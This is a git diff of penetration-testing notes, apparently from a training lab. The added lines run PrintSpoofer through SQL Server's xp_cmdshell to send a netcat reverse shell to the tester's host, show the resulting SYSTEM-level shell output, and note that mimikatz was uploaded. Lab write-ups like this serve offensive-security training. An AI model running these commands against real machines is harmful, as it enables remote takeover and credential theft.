@@ -836,7 +836,8 @@ SQL>
 
 ```
 
-starting the 
+starting the listener with `nc -lvnp 9001` and launching printspoofer:
+
 ```
 SQL> exec xp_cmdshell 'c:\users\public\PrintSpoofer64.exe -c "c:\users\public\nc64.exe 172.16.7.240 9001 -e cmd"'
 output                                                                                                                                                                                                                                                            
@@ -854,3 +855,42 @@ NULL
 SQL> 
 
 ```
+
+```
+nc -lvnp 9001                                                                                                 
+listening on [any] 9001 ...
+connect to [172.16.7.240] from (UNKNOWN) [172.16.7.60] 51486
+Microsoft Windows [Version 10.0.17763.2628]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>whoami
+whoami
+nt authority\system
+
+C:\Windows\system32>
+
+```
+
+```
+C:\Windows\system32>dir c:\users
+dir c:\users
+ Volume in drive C has no label.
+ Volume Serial Number is B8B3-0D72
+
+ Directory of c:\users
+
+04/30/2022  05:05 PM    <DIR>          .
+04/30/2022  05:05 PM    <DIR>          ..
+04/01/2022  09:36 AM    <DIR>          Administrator
+04/11/2022  09:24 PM    <DIR>          administrator.INLANEFREIGHT
+10/06/2021  11:31 AM    <DIR>          lab_adm
+04/30/2022  05:05 PM    <DIR>          mssqlsvc
+11/30/2026  08:03 AM    <DIR>          Public
+               0 File(s)              0 bytes
+               7 Dir(s)  17,248,555,008 bytes free
+
+C:\Windows\system32>
+
+```
+
+mimikatz is uploaded
